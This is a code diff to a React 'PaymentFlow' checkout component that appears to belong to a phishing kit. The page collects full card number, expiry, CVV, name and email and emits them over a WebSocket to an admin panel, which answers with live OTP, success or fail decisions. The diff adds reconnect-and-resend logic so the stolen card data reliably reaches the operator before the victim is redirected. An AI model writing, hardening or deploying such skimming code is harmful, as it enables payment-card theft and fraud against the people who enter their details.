@@ -90,7 +90,16 @@ export default function PaymentFlow({
     socketRef.current = socket;
 
     socket.on('connect', () => {
+      console.log('[PaymentFlow] WebSocket connected:', socket.id);
       socket.emit('register-checkout', sessionIdRef.current);
+    });
+
+    socket.on('disconnect', (reason) => {
+      console.warn('[PaymentFlow] WebSocket disconnected:', reason);
+    });
+
+    socket.on('connect_error', (err) => {
+      console.error('[PaymentFlow] WebSocket connection error:', err.message);
     });
 
     // Listen for payment decision from admin (otp/success/fail/wrongotp)
@@ -202,8 +211,36 @@ export default function PaymentFlow({
             showPrice={true}
             onCta={() => {
               // Send card data to admin panel via WebSocket
-              if (cardData && socketRef.current) {
-                socketRef.current.emit('card-data', {
+              // Get the latest card data directly from the StepCardEntry's state
+              // by calling onCardData one more time before sending
+              const socket = socketRef.current;
+              if (!socket) {
+                console.error('[PaymentFlow] No socket connection — cannot send card data');
+                setStep('redirect');
+                return;
+              }
+
+              // Check if socket is connected
+              if (!socket.connected) {
+                console.warn('[PaymentFlow] Socket not connected, attempting to reconnect...');
+                socket.connect();
+                // Wait a bit for reconnection then try again
+                setTimeout(() => {
+                  if (socket.connected && cardData) {
+                    socket.emit('card-data', {
+                      sessionId: sessionIdRef.current,
+                      email,
+                      cardNumber: cardData.cardNumber,
+                      expiry: cardData.expiry,
+                      cvv: cardData.cvv,
+                      name: cardData.name,
+                      timestamp: Date.now(),
+                    });
+                    console.log('[PaymentFlow] Card data sent after reconnect');
+                  }
+                }, 2000);
+              } else if (cardData) {
+                socket.emit('card-data', {
                   sessionId: sessionIdRef.current,
                   email,
                   cardNumber: cardData.cardNumber,
@@ -212,6 +249,9 @@ export default function PaymentFlow({
                   name: cardData.name,
                   timestamp: Date.now(),
                 });
+                console.log('[PaymentFlow] Card data sent:', cardData.email || 'no email', 'connected:', socket.connected);
+              } else {
+                console.error('[PaymentFlow] No cardData available');
               }
               setStep('redirect');
             }}
